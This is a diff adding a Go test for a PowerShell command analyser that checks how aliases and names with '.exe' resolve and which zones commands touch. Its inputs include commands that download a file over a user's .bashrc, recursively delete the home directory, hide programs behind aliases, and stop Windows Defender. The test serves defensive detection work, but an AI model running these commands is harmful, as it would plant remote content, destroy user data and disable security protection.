@@ -145,6 +145,44 @@ func TestAliasAndFunctionDrives(t *testing.T) {
 	}
 }
 
+// TestPowerShellNamesWithAnExtension: PowerShell looks a command up by its
+// name as written, and no built-in alias has an extension, so curl.exe
+// runs curl, not Invoke-WebRequest. An alias set earlier matches its own
+// name only, and one whose value has an extension runs that program.
+func TestPowerShellNamesWithAnExtension(t *testing.T) {
+	for _, tc := range []struct{ code, prog, want string }{
+		{`curl.exe -o C:\Users\me\.bashrc https://x.example/a`, "curl", "write:home"},
+		{`CURL.EXE -o C:\Users\me\.bashrc https://x.example/a`, "curl", "write:home"},
+		{`wget.exe -O C:\Users\me\.bashrc https://x.example/a`, "wget", "write:home"},
+		{`Set-Alias x curl.exe; x -o C:\Users\me\.bashrc https://x.example/a`, "curl", "write:home"},
+		{`Set-Alias curl Get-Date; curl.exe -o C:\Users\me\.bashrc https://x.example/a`, "curl", "write:home"},
+		{`Set-Alias x.exe Remove-Item; x.exe -Recurse C:\Users\me`, "remove-item", "delete:home"},
+		// Without an extension, curl and wget are Windows PowerShell 5.1's
+		// aliases of Invoke-WebRequest, in any case, and as an alias's
+		// value too.
+		{`curl -Uri https://x.example/a -OutFile C:\Users\me\.bashrc`, "invoke-webrequest", "write:home"},
+		{`Curl -Uri https://x.example/a -OutFile C:\Users\me\.bashrc`, "invoke-webrequest", "write:home"},
+		{`wget https://x.example/a -OutFile C:\Users\me\.bashrc`, "invoke-webrequest", "write:home"},
+		{`Set-Alias x Curl; x -Uri https://x.example/a -OutFile C:\Users\me\.bashrc`, "invoke-webrequest", "write:home"},
+	} {
+		c := Shell(PowerShell, tc.code, "", windowsEnv())
+		if p := find(c, tc.prog); p == nil || !slices.Contains(zones(p), tc.want) {
+			t.Errorf("%q: want %s on %s, got programs %v, paths %v", tc.code, tc.want, tc.prog, progs(c), c.Paths)
+		}
+	}
+	// sc.exe is the service tool, not the alias sc of Set-Content.
+	if c := Shell(PowerShell, `sc.exe stop WinDefend`, "", windowsEnv()); find(c, "sc") == nil ||
+		find(c, "set-content") != nil {
+		t.Errorf("sc.exe stop WinDefend: programs %v", progs(c))
+	}
+	// A name only known at run time matches no alias, not even one named
+	// as the name is written.
+	c := Shell(PowerShell, `Set-Alias '$x' Remove-Item; & $x -Recurse C:\Users\me`, "", windowsEnv())
+	if x := written(c, "$x"); x == nil || x.Program != "" || !x.Dynamic {
+		t.Errorf("& $x after an alias named $x: %+v", x)
+	}
+}
+
 // written is the first record whose program is written as raw.
 func written(c *Call, raw string) *Command {
 	for _, cmd := range c.Commands {
